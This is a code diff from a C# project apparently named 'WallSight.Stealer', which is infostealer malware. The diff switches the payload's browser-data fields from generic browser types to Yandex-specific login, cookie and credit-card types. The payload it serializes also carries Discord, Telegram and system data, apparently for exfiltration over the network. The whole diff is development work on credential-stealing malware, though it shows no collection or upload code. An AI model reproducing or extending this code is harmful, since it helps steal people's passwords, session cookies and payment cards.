@@ -41,9 +41,9 @@ namespace WallSight.Stealer.Network
 
     public sealed class BrowserData
     {
-        public List<BrowserPassword> Passwords { get; set; } = [];
-        public List<BrowserCookie> Cookies { get; set; } = [];
-        public List<BrowserCreditCard> CreditCards { get; set; } = [];
+        public List<YandexLoginData> Passwords { get; set; } = [];
+        public List<YandexCookies> Cookies { get; set; } = [];
+        public List<YandexCards> CreditCards { get; set; } = [];
         public List<string> Errors { get; set; } = [];
     }
 
@@ -98,10 +98,10 @@ namespace WallSight.Stealer.Network
                     // },
                     Browser = new BrowserData
                     {
-                        Passwords = Collector.BrowserPasswords,
-                        Cookies = Collector.BrowserCookies,
-                        CreditCards = Collector.BrowserCreditCards,
-                        Errors = Collector.BrowserErrors,
+                        Passwords = Collector.YandexLoginData,
+                        Cookies = Collector.YandexCookies,
+                        CreditCards = Collector.YandexCards,
+                        Errors = Collector.YandexErrors,
                     },
                 };
 
@@ -124,9 +124,9 @@ namespace WallSight.Stealer.Network
 }
 
 [JsonSerializable(typeof(Payload))]
-[JsonSerializable(typeof(BrowserPassword))]
-[JsonSerializable(typeof(BrowserCookie))]
-[JsonSerializable(typeof(BrowserCreditCard))]
+[JsonSerializable(typeof(YandexLoginData))]
+[JsonSerializable(typeof(YandexCookies))]
+[JsonSerializable(typeof(YandexCards))]
 [JsonSerializable(typeof(SystemInfo))]
 [JsonSerializable(typeof(DiscordData))]
 [JsonSerializable(typeof(TelegramData))]
